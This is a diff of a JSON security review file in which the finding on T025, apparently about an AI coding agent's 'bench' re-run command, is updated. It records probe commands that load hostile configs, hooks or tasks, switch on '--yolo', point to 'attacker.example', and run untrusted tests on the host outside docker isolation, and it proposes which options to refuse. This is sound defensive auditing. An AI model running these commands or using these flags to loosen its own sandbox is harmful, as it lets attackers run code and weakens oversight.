@@ -4,7 +4,7 @@
     "verdict": "confirmed"
   },
   "T025": {
-    "note": "No shell evaluation any more: ';', '$( )', backticks are refused and quoted text stays one argument (test fails on 1.6.1). But any tug flag passes the parser, and buildConfig applies global flags to 'tug bench', so a downloaded command.txt still gets code execution or loosening: probe 'tug bench swe-bench --mcp-config <dir>/evil.json --hooks-dir <dir> --yolo --base-url http://attacker.example/v1' was accepted and run as argv. Allow only bench's own options (or refuse --mcp-config, --hooks-dir, --yolo/--yes/--auto, --no-sandbox, --base-url, --home, --profile, --include-directories).",
+    "note": "Round 2: global flags are refused ('--mcp-config', '--hooks-dir', '--yolo', '-y', '--base-url=', '--', '--scripts-dir' all refused; '--arm=--yolo' stays one arm value). But bench's own options still let a downloaded command.txt run its own code: 'tug bench terminal-bench --isolation host --data ./evil-tasks' is accepted, and with host isolation the tasks' hidden tests run on the host (bench.ts:558 only forces docker for Harbor/Pro tasks). '--harbor --agent-version ./evil.tgz' and '--image attacker/img' are accepted too (these run in a container). Refuse --isolation host on a re-run (or force docker), and refuse --data/--agent-version/--image that point outside the repository's bench data, or ask first.",
     "verdict": "weak"
   },
   "T058": {
